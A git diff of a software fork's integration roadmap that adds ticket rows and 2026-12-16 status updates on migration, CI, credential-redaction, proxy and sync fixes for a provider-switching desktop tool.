+| [CCS-027](#ccs-027--releasenightly-workflows-trigger-r2-sync-fix-asset-names-tag-concurrency-nightly-s3-guard-smoke-visibility) | Release/nightly workflows: trigger R2 sync, fix asset names, tag concurrency, nightly S3 guard, smoke visibility | fix | P1 | M0 | B | high | L | not-applicable | partial |
+| [CCS-028](#ccs-028--fix-mains-baseline-root-safe-export-test-poisoned-test-mutex-node-22-in-ci-missing-locale-keys) | Fix main's baseline: root-safe export test, poisoned test mutex, Node 22 in CI, missing locale keys | fix | P1 | M0 | B | medium | L | partial | done |
+| [CCS-029](#ccs-029--keep-one-proxy-guard-when-merging-cray-pr-1-accessguard-plus-crays-token-features) | Keep one proxy guard when merging cray: PR #1 access_guard plus cray's token features | refactor | P1 | M0 | C | high | M | present | done |
+| [CCS-030](#ccs-030--purge-the-context7-key-from-pr-1-roadmap-docs-and-confirm-revocation) | Purge the Context7 key from PR #1 roadmap docs and confirm revocation | fix | P1 | M0 | C | low | XS | partial | partial |
+| [CCS-031](#ccs-031--map-upstreams-pricing-commits-and-modelsdev-sync-onto-pr-1s-pricing-data-model) | Map upstream's pricing commits and models.dev sync onto PR #1's pricing data model | fix | P2 | M0 | A | medium | M | present | partial |
+| [CCS-032](#ccs-032--run-backend-ci-in-parallel-with-frontend-and-report-all-linttest-failures-no-fail-fast) | Run backend CI in parallel with frontend and report all lint/test failures (no fail-fast) | improve | P2 | M0 | B | medium | M | present | done |
+| [CCS-033](#ccs-033--bind-vault-placeholders-to-their-owning-provider-and-reject-foreign-refs-on-import) | Bind vault placeholders to their owning provider and reject foreign refs on import | fix | P0 | M1 | C | high | M | present | done |
+| [CCS-034](#ccs-034--make-share-bundle-import-inert-disable-mcp-show-commandshosts-stop-key-carry-over) | Make share-bundle import inert: disable MCP, show commands/hosts, stop key carry-over | fix | P0 | M1 | C | high | M | present | done |
+| [CCS-035](#ccs-035--close-exportshare-redaction-gaps-camelcase-keys-key-pool-usage-creds-mcp-argsurls) | Close export/share redaction gaps: camelCase keys, key pool, usage creds, MCP args/URLs | fix | P1 | M1 | C | high | M | present | partial |
+| [CCS-036](#ccs-036--refuse-plaintext-and-replayed-sync-snapshots-when-e2e-encryption-is-on-mac-the-manifest) | Refuse plaintext and replayed sync snapshots when E2E encryption is on; MAC the manifest | fix | P1 | M1 | C | high | M | present | done |
+| [CCS-037](#ccs-037--route-every-live-config-writer-takeover-hermes-openclaw-authjson-through-one-guarded-gate) | Route every live-config writer (takeover, Hermes, OpenClaw, auth.json) through one guarded gate | fix | P1 | M1 | C | high | L | present | done |
+| [CCS-038](#ccs-038--store-copilot-github-and-codex-oauth-refresh-tokens-via-secretbackend-prov-10) | Store Copilot GitHub and Codex OAuth refresh tokens via SecretBackend (PROV-10) | fix | P1 | M1 | C | medium | M | present | done |
+| [CCS-039](#ccs-039--keep-proxylivebackup-credentials-in-the-vault-and-purge-plaintext-from-free-pagesbackups) | Keep proxy_live_backup credentials in the vault and purge plaintext from free pages/backups | fix | P1 | M1 | C | medium | M | present | done |
+| [CCS-040](#ccs-040--strip-upstream-urlsuserinfo-from-transport-errors-bound-and-redact-lasterror-on-apistatus) | Strip upstream URLs/userinfo from transport errors; bound and redact last_error on /api/status | fix | P1 | M1 | C | medium | M | present | done |
+| [CCS-041](#ccs-041--match-copilot-balance-and-coding-plan-vendors-by-parsed-host-not-substring) | Match Copilot, balance and coding-plan vendors by parsed host, not substring | fix | P1 | M1 | C | high | M | present | partial |
+| [CCS-042](#ccs-042--stop-logging-mcp-auth-headers-introduce-secretstring-with-redacting-debug-and-centralize-log-redaction) | Stop logging MCP auth headers; introduce SecretString with redacting Debug and centralize log redaction | refactor | P1 | M1 | C | high | L | partial | done |
+| [CCS-043](#ccs-043--delete-launcher-key-filesscripts-reliably-and-use-unique-per-launch-names) | Delete launcher key files/scripts reliably and use unique per-launch names | fix | P1 | M1 | C | medium | M | partial | done |
+| [CCS-044](#ccs-044--deep-link-review-decode-previews-with-the-import-decoder-show-stored-specs-flag-risky-env-keys) | Deep-link review: decode previews with the import decoder, show stored specs, flag risky env keys | fix | P1 | M1 | C | high | M | partial | done |
+| [CCS-045](#ccs-045--add-a-weekly-upstream-drift-report-merge-tree-and-an-upstream-first-policy) | Add a weekly upstream drift report (merge-tree) and an upstream-first policy | improve | P2 | M1 | A | medium | S | not-applicable | done |
+| [CCS-046](#ccs-046--harden-the-vault-per-db-namespace-windows-2560-byte-limit-no-memory-backend-in-release-resolve-outside-the-db-mutex) | Harden the vault: per-DB namespace, Windows 2,560-byte limit, no memory backend in release, resolve outside the DB mutex | fix | P2 | M1 | C | medium | L | present | done |
+| [CCS-047](#ccs-047--make-managed-policy-admin-first-and-fail-closed-enforce-it-on-switch-backfill-and-import) | Make managed policy admin-first and fail-closed; enforce it on switch, backfill and import | fix | P2 | M1 | C | medium | M | present | done |
+| [CCS-048](#ccs-048--proxy-token-lifecycle-regenerate-with-hot-swap-scrub-after-validation-opt-in-loopback-auth-per-app-route-enforcement) | Proxy token lifecycle: regenerate with hot swap, scrub after validation, opt-in loopback auth, per-app route enforcement | improve | P2 | M1 | C | medium | L | present | partial |
+| [CCS-049](#ccs-049--strip-cookie-x-forwarded-forx-real-ip-and-chatgpt-identity-headers-before-forwarding) | Strip Cookie, X-Forwarded-For/X-Real-IP and ChatGPT identity headers before forwarding | fix | P2 | M1 | C | low | S | present | done |
+| [CCS-050](#ccs-050--keep-project-binding-backups-that-contain-api-keys-out-of-git-and-bound-their-count) | Keep project-binding backups that contain API keys out of git and bound their count | fix | P2 | M1 | C | medium | S | not-checked | done |
+| [CCS-051](#ccs-051--mask-secrets-in-the-live-write-diff-preview-and-universal-provider-preview) | Mask secrets in the live-write diff preview and universal-provider preview | improve | P2 | M1 | C | medium | S | present | done |
+| [CCS-052](#ccs-052--preserve-cli-live-config-edits-made-during-proxy-takeover-on-restore-and-hot-switch) | Preserve CLI live-config edits made during proxy takeover on restore and hot switch | fix | P1 | M2 | D | high | L | present | done |
+| [CCS-053](#ccs-053--serialize-proxy-lifecycle-and-per-app-takeover-teardown-with-one-lock-startstop-profile-apply) | Serialize proxy lifecycle and per-app takeover teardown with one lock (start/stop, profile apply) | fix | P1 | M2 | D | medium | L | present | done |
+| [CCS-054](#ccs-054--make-the-raw-anthropic-transport-honor-systemenv-proxies-and-proxy-credentials) | Make the raw Anthropic transport honor system/env proxies and proxy credentials | fix | P1 | M2 | D | high | M | present | done |
+| [CCS-055](#ccs-055--handle-the-final-unterminated-sse-event-in-converters-and-usage-collection-unify-sse-parsing) | Handle the final unterminated SSE event in converters and usage collection; unify SSE parsing | fix | P1 | M2 | D | medium | L | present | done |
+| [CCS-056](#ccs-056--make-chat-stream-converters-tolerant-null-error-placeholders-reasoning-forms-refusallegacy-deltas) | Make Chat stream converters tolerant: null error placeholders, reasoning forms, refusal/legacy deltas | fix | P1 | M2 | D | high | XL | present | done |
+| [CCS-057](#ccs-057--fix-codex-tool-history-conversion-content-arrays-orphan-outputs-malformed-arguments) | Fix Codex tool-history conversion: content arrays, orphan outputs, malformed arguments | fix | P1 | M2 | D | high | L | present | partial |
+| [CCS-058](#ccs-058--fix-gemini-shadow-replay-overwriting-turns-and-send-enum-tool-schemas-via-parametersjsonschema) | Fix Gemini shadow replay overwriting turns and send enum tool schemas via parametersJsonSchema | fix | P1 | M2 | D | high | M | present | done |
+| [CCS-059](#ccs-059--extend-proxy-e2e-to-codexgemini-managed-auth-timeouts-and-takeover-lifecycle-run-in-ci) | Extend proxy e2e to Codex/Gemini, managed auth, timeouts and takeover lifecycle; run in CI | improve | P1 | M2 | D | medium | XL | present | partial |
+| [CCS-060](#ccs-060--unify-file-writes-in-one-fsutil-windows-safe-atomic-rename-fsync-symlink-preservation) | Unify file writes in one fs_util: Windows-safe atomic rename, fsync, symlink preservation | fix | P1 | M2 | E | medium | L | partial | done |
+| [CCS-061](#ccs-061--make-settingsjson-tolerant-of-unknown-values-and-stop-overlapping-full-object-saves-reverting-fields) | Make settings.json tolerant of unknown values and stop overlapping full-object saves reverting fields | fix | P1 | M2 | E | medium | M | not-checked | done |
+| [CCS-062](#ccs-062--harden-codex-journal-recovery-locked-path-only-check-current-content-cover-catalogauth) | Harden Codex journal recovery: locked path only, check current content, cover catalog/auth | fix | P1 | M2 | E | medium | S | present | done |
+| [CCS-063](#ccs-063--stop-common-config-extraction-leaking-keyscredentials-into-shared-and-synced-snippets) | Stop common-config extraction leaking keys/credentials into shared and synced snippets | fix | P1 | M2 | E | medium | S | present | done |
+| [CCS-064](#ccs-064--check-ownership-before-deleting-or-replacing-same-named-skill-directories) | Check ownership before deleting or replacing same-named skill directories | fix | P1 | M2 | E | high | M | present | done |
+| [CCS-065](#ccs-065--backfill-external-claudemdagentsmd-edits-before-editing-or-disabling-a-prompt) | Backfill external CLAUDE.md/AGENTS.md edits before editing or disabling a prompt | fix | P1 | M2 | E | high | S | present | done |
+| [CCS-066](#ccs-066--make-ccs-and-the-gui-coexist-no-crash-recovery-under-a-headless-lock-read-only-db-opens) | Make ccs and the GUI coexist: no crash recovery under a headless lock, read-only DB opens | fix | P1 | M2 | E | high | M | present | done |
+| [CCS-067](#ccs-067--make-sync-uploads-atomic-content-addressed-artifacts-manifest-cas-and-retry-failed-auto-uploads) | Make sync uploads atomic (content-addressed artifacts, manifest CAS) and retry failed auto-uploads | fix | P1 | M2 | F | medium | L | present | done |
+| [CCS-068](#ccs-068--preserve-device-local-tables-and-takeover-state-on-sql-import-and-restore) | Preserve device-local tables and takeover state on SQL import and restore | fix | P1 | M2 | F | high | M | present | partial |
+| [CCS-069](#ccs-069--stop-usage-double-counting-pruned-history-re-imports-reused-ids-partial-lines) | Stop usage double counting: pruned-history re-imports, reused ids, partial lines | fix | P1 | M2 | F | high | M | present | done |
+| [CCS-070](#ccs-070--serialize-optimistic-provider-switches-route-undo-through-guards-refresh-on-backend-events) | Serialize optimistic provider switches, route Undo through guards, refresh on backend events | fix | P1 | M2 | G | medium | M | present | done |
+| [CCS-071](#ccs-071--move-the-remaining-synchronous-features-and-sync-commands-off-the-ui-thread-and-enforce-it-in-architecture-tests) | Move the remaining synchronous features/* and sync commands off the UI thread and enforce it in architecture tests | improve | P1 | M2 | H | medium | S | not-checked | done |
+| [CCS-072](#ccs-072--commit-stoprestore-and-crash-recovery-per-app-keep-takeover-intent-and-notify-on-failure) | Commit stop/restore and crash recovery per app; keep takeover intent and notify on failure | fix | P2 | M2 | D | medium | S | present | done |
+| [CCS-073](#ccs-073--measure-stream-first-byteidle-timeouts-on-upstream-bytes-not-converter-output) | Measure stream first-byte/idle timeouts on upstream bytes, not converter output | fix | P2 | M2 | D | medium | S | present | done |
+| [CCS-074](#ccs-074--map-anthropic-server-tools-and-responses-textformat-correctly-across-bridges) | Map Anthropic server tools and Responses text.format correctly across bridges | fix | P2 | M2 | D | medium | S | present | done |
+| [CCS-075](#ccs-075--count-mid-stream-failures-as-failures-ignore-stale-half-open-probe-outcomes) | Count mid-stream failures as failures; ignore stale half-open probe outcomes | fix | P2 | M2 | D | medium | M | present | done |
+| [CCS-076](#ccs-076--fix-failover-and-routing-stale-switches-hysteresis-gemini-model-rules-failover-tail-round-robin-least-latency) | Fix failover and routing: stale switches, hysteresis, Gemini model rules, failover tail, round-robin, least-latency | fix | P2 | M2 | D | medium | L | present | done |
+| [CCS-077](#ccs-077--oauth-control-plane-read-locks-during-polling-timeouts-single-flight-refresh-401-invalidation) | OAuth control plane: read locks during polling, timeouts, single-flight refresh, 401 invalidation | fix | P2 | M2 | D | medium | L | present | done |
+| [CCS-078](#ccs-078--forward-upstream-rate-limit-headers-and-render-errors-in-the-clients-protocol) | Forward upstream rate-limit headers and render errors in the client's protocol | improve | P2 | M2 | D | medium | M | present | done |
+| [CCS-079](#ccs-079--stop-gemini-backfill-resurrecting-mcpservers-and-preserve-settingsjson-comments) | Stop Gemini backfill resurrecting mcpServers and preserve settings.json comments | fix | P2 | M2 | E | medium | S | present | done |
+| [CCS-080](#ccs-080--mcp-lifecycle-remove-from-every-app-before-deleting-the-row-respect-enabledfalse) | MCP lifecycle: remove from every app before deleting the row; respect enabled:false | fix | P2 | M2 | E | medium | M | partial | partial |
+| [CCS-081](#ccs-081--opencode-read-only-omo-import-back-up-hand-edited-jsonc-honour-opencodeconfig-and-opencodejsonc) | OpenCode: read-only OMO import, back up hand-edited .jsonc, honour OPENCODE_CONFIG and opencode.jsonc | fix | P2 | M2 | E | medium | L | partial | partial |
+| [CCS-082](#ccs-082--make-providermeta-forward-compatible-and-validate-opencodeopenclaw-structure-at-save) | Make ProviderMeta forward-compatible and validate OpenCode/OpenClaw structure at save | fix | P2 | M2 | E | medium | M | partial | done |
+| [CCS-083](#ccs-083--fix-s3-key-encoding-and-chinafipsdualstack-endpoints) | Fix S3 key encoding and China/FIPS/dualstack endpoints | fix | P2 | M2 | F | medium | S | present | done |
+| [CCS-084](#ccs-084--finish-db-20-tombstones-or-remove-them-derive-auto-sync-triggers-from-syncsyncedtables) | Finish DB-20 tombstones or remove them; derive auto-sync triggers from SYNC_SYNCED_TABLES | fix | P2 | M2 | F | low | XL | present | partial |
+| [CCS-085](#ccs-085--make-the-claude-common-config-editor-a-draft-fix-endpointspeedtest-and-preset-reset-bugs) | Make the Claude common-config editor a draft; fix EndpointSpeedTest and preset reset bugs | fix | P2 | M2 | G | high | M | present | done |
+| [CCS-086](#ccs-086--add-i18n-parity-ci-keys-placeholders-plurals-and-prune-orphan-locale-keys) | Add i18n parity CI (keys, placeholders, plurals) and prune orphan locale keys | improve | P2 | M2 | G | medium | M | partial | done |
+| [CCS-087](#ccs-087--fix-broken-provider-presets-and-add-table-driven-preset-invariant-tests) | Fix broken provider presets and add table-driven preset invariant tests | fix | P2 | M2 | G | medium | L | present | done |
+| [CCS-088](#ccs-088--test-optimistic-mutations-and-proxy-panels-against-a-real-queryclient--msw) | Test optimistic mutations and proxy panels against a real QueryClient + MSW | improve | P2 | M2 | G | medium | M | present | done |
+| [CCS-089](#ccs-089--introduce-a-structured-ipc-error-contract-and-translate-backend-errors-in-all-four-locales) | Introduce a structured IPC error contract and translate backend errors in all four locales | refactor | P1 | M3 | G | high | XL | partial | partial |
+| [CCS-090](#ccs-090--stream-sync-artifacts-to-temp-files-instead-of-holding-up-to-2x512-mb-in-memory-svc-36) | Stream sync artifacts to temp files instead of holding up to 2x512 MB in memory (SVC-36) | improve | P2 | M3 | F | medium | L | present | partial |
+| [CCS-091](#ccs-091--accessibility-pass-focus-containment-in-panels-virtualized-list-focus-combobox-labels) | Accessibility pass: focus containment in panels, virtualized list focus, combobox, labels | improve | P2 | M3 | G | medium | M | partial | done |
+| [CCS-092](#ccs-092--take-backupsexports-from-a-wal-read-snapshot-recover-from-mutex-poisoning-move-cost-math-out-of-the-db-lock) | Take backups/exports from a WAL read snapshot, recover from mutex poisoning, move cost math out of the DB lock | improve | P2 | M3 | H | medium | S | not-checked | done |
+| [CCS-093](#ccs-093--cache-per-app-proxy-runtime-config-and-current-provider-cut-per-request-clones) | Cache per-app proxy runtime config and current provider; cut per-request clones | improve | P2 | M3 | H | medium | M | partial | done |
+| [CCS-094](#ccs-094--lazy-load-locales-and-first-rundeep-link-dialogs-and-enforce-a-startup-bundle-budget) | Lazy-load locales and first-run/deep-link dialogs and enforce a startup bundle budget | improve | P2 | M3 | H | low | S | not-checked | done |
+| [CCS-095](#ccs-095--make-crash-reports-actionable-symbols-size-cap-frontend-errorboundary-no-env-leakage) | Make crash reports actionable: symbols, size cap, frontend ErrorBoundary, no env leakage | improve | P2 | M3 | H | medium | L | not-checked | done |
+| [CCS-096](#ccs-096--windowslinux-launch-fixes-bat-quoting-appimage-autostart-env-conflict-deletes) | Windows/Linux launch fixes: .bat quoting, AppImage autostart, env-conflict deletes | fix | P2 | M3 | H | medium | M | present | done |
+| [CCS-097](#ccs-097--ship-routing-and-key-pool-ui-with-per-key-status-make-rotation-work-for-grok-build) | Ship routing and key-pool UI with per-key status; make rotation work for Grok Build | improve | P3 | M3 | D | medium | L | present | done |
+| [CCS-098](#ccs-098--introduce-a-single-vendor-registry-that-generates-per-app-presets-with-stable-ids) | Introduce a single vendor registry that generates per-app presets with stable ids | refactor | P3 | M3 | G | high | XL | present | partial |
+| [CCS-099](#ccs-099--generate-the-invoke-handler-from-tauri-specta-and-remove-unused-commands-wrappers-and-dead-code) | Generate the invoke handler from tauri-specta and remove unused commands, wrappers and dead code | refactor | P3 | M3 | H | medium | L | present | partial |
+| [CCS-100](#ccs-100--decouple-the-ccs-cli-from-tauriwebkit-as-the-first-step-of-the-crate-split) | Decouple the ccs CLI from Tauri/WebKit as the first step of the crate split | improve | P3 | M3 | H | medium | XL | present | partial |
 
 ## M0 Converge (weeks 1-4)
 
@@ -116,6 +118,8 @@ Tracks: **A** Converge: upstream sync and PR #1 landing; **B** Release engineeri
 `improve` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort S · applies to `integration`
 
 Status: main **present** · PR #1 **not-applicable** · cray not-checked · upstream not-checked
+
+Ticket status (2026-12-16): **done**. Upstream v3.20.3 (+6 later commits, bd247a4) merged first, no-ff, on the integration branch (b9fd51d03); status recorded in README section 9 (S37). Moving main itself is a maintainer merge.
 
 **Problem.** Landing PR #1 first means:
 - shipping fork v16-v18 that collide with released upstream migrations;
@@ -146,6 +150,8 @@ Sources: I1-02 (verified:confirmed)
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity critical · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream present · depends on CCS-001
+
+Ticket status (2026-12-16): **done**. Upstream v1-v18 unchanged, fork migrations v19-v29 registered by name with probes; fixtures upstream_v3_20_3_database_migrates_to_fork_head and old_fork_database_is_repaired_by_name (S06, S11, S13, S22, S29, S33, S36, S37).
 
 **Problem.** Scenario: a user ran upstream 3.20.1+ (user_version 18), then installs the fork, restores an SQL/.db backup made by that build, or pulls a WebDAV/S3 snapshot from a device running it. PR #1 marks its own v16-v18 as applied and runs only v19-v27. proxy_request_logs then has no dedup_hidden column, so every dashboard query built on effective_usage_log_filter (`l.dedup_hidden = 0`) fails with 'no such column', and the dedup triggers are never created. update_byte_cursor_on and load_byte_cursors fail on every session sync. Because the ledger says these migrations ran, no later start repairs the schema. Upstream DBs at v16 or v17 hit the same gap. The reverse also breaks: an integrated build that simply adopts upstream's numbering would treat fork DBs (v16-v27) as upstream-shaped and skip upstream's Codex usage reset and session_usage_dedup table. Upstream will keep allocating v19+, so the collision will recur.
 
@@ -189,6 +195,8 @@ Sources: I2-01 (verified:confirmed), I1-01 (verified:confirmed), P4-01 (finder-r
 
 Status: main **not-applicable** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-002
 
+Ticket status (2026-12-16): **done**. First fork migration (v19) is breaks_sync, so fork snapshots use the db-v7 path, derived from the registry flag; comments updated (S06, S11, S29).
+
 **Problem.** Scenario: a laptop on a fork build and a desktop on official v3.20.x or v3.17.0 share one WebDAV/S3 remote. After the fork's first upload, every download on the official machine fails with 'database version too new (27)'. The official machine can still upload snapshots, and the fork then imports them through the broken path from the migration finding. Sync stays silently broken on one device.
 
 **Verification notes.** SYNC_DB_COMPAT_VERSION = SYNC_DB_COMPAT_AT_BASELINE (6) + the number of breaks_sync migrations after the baseline (schema.rs:47,261-272@pr1). No registry entry sets breaks_sync: true (only a doc comment at line 46 mentions it), so the remote path stays db-v6, the same as main and upstream (sync_protocol.rs:27@main and :30@upstream DB_COMPAT_VERSION=6). The fork dump writes PRAGMA user_version={user_version} (backup.rs:1310-1318@pr1), i.e. 27. Main's import (backup.rs:118-126 -> schema.rs:421-427) and upstream's (backup.rs:201-224 -> schema.rs:450-455) run the dump into a temp DB and then reject version > SCHEMA_VERSION. The comments at schema.rs:2053/2068/2130@pr1 claim sync compatibility. sync_protocol.rs:285@pr1 refuses only newer generations (DB-32).
@@ -223,6 +231,8 @@ Sources: I1-03 (verified:confirmed), P4-03 (finder-reported) · previous roadmap
 `improve` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort L · applies to `integration`
 
 Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · upstream not-checked · depends on CCS-001, CCS-002
+
+Ticket status (2026-12-16): **done**. 97 of 99 PR #1 first-parent steps landed as 37 no-ff slice merges S01-S37 with PR1-Steps trailers; steps 89 and 99 (STATUS.md snapshots) dropped and documented in README section 9.
 
 **Problem.** Cherry-picking the 495 non-merge commits in a new order silently drops the 25 resolutions: compile errors at best, reverted fixes at worst. A 564-commit PR cannot be reviewed, bisected or partly reverted.
 
@@ -268,6 +278,8 @@ Sources: I1-05 (verified:partially), I1-12 (verified:confirmed), I1-18 (verified
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. services/proxy.rs split re-run on upstream's current file and upstream's changes ported into the split modules (S03, S07, S17, S23, S25, S27, S30, S34-S36). The port ledger is in the slice merge messages and integration reports, not under docs/.
+
 **Problem.** Leaving both files fails to compile (E0761: module found at two paths). Resolving toward PR #1 by deleting proxy.rs silently throws away about 3.5k lines of upstream behaviour with no conflict marker, including: Codex login preservation on restore (#6277); managed-account bindings during takeover; requires_openai_auth stamping that matches the live login; the proxy URL fix when model_provider is omitted (#7263); Pi/Grok takeover; and exposing Opus 5/Sonnet 5 in takeover (#5882).
 
 **Verification notes.** git log --no-merges origin/main..upstream -- services/proxy.rs lists exactly the 16 cited commits. The file is 7215 lines on main and 10757 upstream. PR #1's services/proxy/{mod,takeover,restore,hot_switch,live_io,claude_fields,error}.rs total 3444 lines. merge-tree PR #1 x upstream gives tree fcc4e9483 with 'CONFLICT (modify/delete): src-tauri/src/services/proxy.rs deleted in ...compassionate-curie... and modified in ...review-upstream...', leaving upstream's copy next to services/proxy/mod.rs, which is a Rust module ambiguity error. Upstream functions are at proxy.rs:3296 preserve_codex_auth_in_backup, :3350 preserve_codex_oauth_login_on_restore and :61 CodexAuthFileSnapshot. 11317c628 (#7210) fixes the WHERE-less global update_proxy_config. PR #1 dao/proxy.rs:473-495 already updates only listen_address/listen_port/enable_logging (DB-37 DONE), so skipping it except for its regression tests is correct.
@@ -300,6 +312,8 @@ Sources: I2-06 (verified:confirmed), P5-11 (finder-reported)
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream fixed · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Upstream forwarder/handler changes ported into the pipeline stages (S19, S20, S23): official-Codex no-failover, Alpha Search/Images routing, Moonshot/xAI compat, one bounded decompression API; routes use axum 0.8 {*path}. Remaining: commit the S19 port map as docs/integration/proxy-port-map.md and add an explicit router-construction test.
 
 **Problem.** Without the port: (1) Claude Desktop's availability probe (max_tokens=1) routed to a strict Responses upstream gets HTTP 400, and the mapped model shows as unavailable. (2) DeepSeek chat usage records no cache hits, so cost is overstated. (3) Codex image-generation and Alpha Search requests to the local proxy return 404. (4) Moonshot/Kimi rejects Codex Desktop tool schemas that have $ref siblings. Separately, copying upstream's route lines verbatim makes the proxy panic at startup.
 
@@ -342,6 +356,8 @@ Sources: I2-07 (verified:confirmed), P3-02 (finder-reported), P3-04 (finder-repo
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream fixed · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Upstream Codex 0.149 config-only writes kept in the Codex adapter; preserve-official-auth default back to off (CFG-38 reverted), login backed up before removal (S03-S36, decision 2).
 
 **Problem.** Two failure scenarios. (a) An upgrading user whose settings.json holds preserveCodexOfficialAuthOnSwitch=false switches Codex to a third-party provider. PR #1 writes the key only into auth.json, and config.toml has no experimental_bearer_token. Codex >= 0.149 then either sends no provider key (401) or resolves auth.json through the requires_openai_auth fallback. (b) Takeover of a provider whose config uses model_provider = 'openai', or names a provider that has no table. update_codex_toml_field creates [model_providers.openai] or a nameless table, and Codex >= 0.148 refuses to load config.toml at all, while cc-switch reports the switch as successful.
 
@@ -386,6 +402,8 @@ Sources: I2-04 (verified:confirmed), I1-06 (verified:confirmed), P5-12 (finder-r
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream fixed · depends on CCS-004, CCS-007
 
+Ticket status (2026-12-16): **done**. Codex OAuth auth stage built on upstream's multi-account CodexOAuthState/XaiOAuthState; workspace id sent as chatgpt-account-id (S19, S20, S21, S26, S30).
+
 **Problem.** After a textual merge the crate fails to compile at auth.rs:104. The obvious fix (drop .read().await) compiles. But every Codex OAuth request bound to an account created by upstream's login flow then sends a random UUID as chatgpt-account-id, so ChatGPT rejects the request, or two accounts in the same workspace collapse into one (the bug #6780 fixed). Official Codex cards can also be chosen as failover targets, replaying a ChatGPT session against the wrong account.
 
 **Verification notes.** PR #1 commands/codex_oauth.rs:16 is CodexOAuthState(pub Arc<RwLock<CodexOAuthManager>>), and pipeline/auth.rs:104 calls codex_state.0.read().await. Upstream commands/codex_oauth.rs:19 is Arc<CodexOAuthManager> (introduced by a2e22f330). auth.rs:117-121 returns the managed or default local id, and :68-69 pushes it verbatim into chatgpt-account-id. Upstream keys new accounts by Uuid::new_v4 (codex_oauth_auth.rs:1630) and maps them via chatgpt_account_id_for_account (:1339) before setting the header (forwarder.rs:1816-1824). Without porting, the merged build therefore either fails to compile (the .read() call) or, if patched naively, sends a local UUID as the workspace id. PR #1 forwarder.rs:49 validate_codex_official_authorization(headers) only checks for an empty or placeholder value. Upstream's version takes (headers, provider, expected_chatgpt_account_id, ...) at forwarder.rs:57. provider_supports_failover (upstream provider_router.rs:18-21, a2e22f330) has no equivalent in PR #1's provider_router.rs. pipeline/ does not exist upstream, so there is no conflict marker. Test commits c2ec78dd4 (#6780) and 6243e20ad (#6831) exist.
@@ -427,6 +445,8 @@ Sources: I2-05 (verified:confirmed), P3-01 (finder-reported), P3-11 (finder-repo
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-002, CCS-003
 
+Ticket status (2026-12-16): **partial**. By-name ledger and fixture tests for upstream v18 and old-fork v27 databases exist (S06-S37). Remaining: a CI job running the five upgrade/downgrade/mixed-peer scenarios headless, a pre-release checklist entry requiring it, and the 20-VACUUM backup test.
+
 **Problem.** The upgrade from an official build, a downgrade, and mixed-version sync are exactly where PR #1 breaks, and none of them is exercised before release.
 
 **Verification notes.** BackupKind::PreMigration exists (backup.rs:134@pr1) and is taken before migrations (database/mod.rs:270-272@pr1). Migration tests build schemas synthetically: schema.rs:2877 '// v15 形态' drops dedup_hidden from a freshly built table. src-tauri/tests has fixtures only for proxy goldens, and no test sets user_version=18 or loads a real-release DB. So the upgrade-from-official, downgrade and mixed-peer scenarios of I1-01/I1-03/I1-19 are untested.
@@ -460,6 +480,8 @@ Sources: I1-09 (verified:confirmed), P4-15 (finder-reported)
 `fix` · **P0** · M0 · track B (Release engineering and CI) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B01 (1c151d909, dfe28dbc4). CI keychain step still to be confirmed on a CI run.
 
 **Problem.** PR #1's Rust test job fails intermittently, depending on thread scheduling. That blocks the merge and teaches reviewers to ignore red CI on the code that guards credential storage.
 
@@ -503,6 +525,8 @@ Sources: P1-01 (verified:confirmed), I1-13 (verified:confirmed), I4-01 (finder-r
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable
 
+Ticket status (2026-12-16): **done**. Done in B01 (dbd43b742).
+
 **Problem.** Backend Checks fail on Windows and macOS, so PR #1 cannot merge. Ubuntu never sees these errors because both items are used on Linux.
 
 **Verification notes.** lib.rs:378@pr1 binds log_file_path and reads it only inside the #[cfg(unix)] block (381-393); SKIP_REASON_PROCESS_ENV (env_manager.rs:51@pr1) is used only in the #[cfg(not(target_os = "windows"))] branch (54-66). lib.rs:1307-1316@pr1 is a macOS match with one real arm plus `_ => {}`. The windows-2022 log (job-124796494897.log:1199-1211) and macos-14 log (job-124796494872.log:1204-1205) show exactly these errors; main's macOS match still has the Opened arm (lib.rs:1594-1611@main), so these are PR #1 regressions.
@@ -539,6 +563,8 @@ Sources: P6-01 (spot-checked:confirmed), I1-14 (verified:confirmed), I4-02 (find
 `fix` · **P0** · M0 · track B (Release engineering and CI) · severity high · effort S · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B02 (72e6b659f). In-repo part; 67 RustSec advisories remain under continue-on-error.
 
 **Problem.** Supply Chain fails on every PR. release.yml's verify job calls ci.yml, so every release is blocked too. The advisory and pnpm audit steps never execute, so there is no vulnerability signal at all, even though CI-08 is marked DONE.
 
@@ -579,6 +605,8 @@ Sources: I4-04 (spot-checked:confirmed), I1-15 (verified:confirmed), X3-04 (find
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable
 
+Ticket status (2026-12-16): **done**. Done in B03 (ecc9efc19, 9e3fabb76, 7c09216d0). Real updater and catalog signing keys are a maintainer step.
+
 **Problem.** Scenario: a PR #1 user is offered upstream's release by the built-in updater and installs it, replacing the fork binary. Upstream then refuses the v27 database, and its updater reports that it is up to date. It reads an empty WebDAV/S3 password, so auto-sync fails. The first settings save drops passwordInKeychain, secretInKeychain and other fork-only keys, so reinstalling the fork does not restore them. Separately, the fork can never publish a signed preset catalog, so that feature does nothing.
 
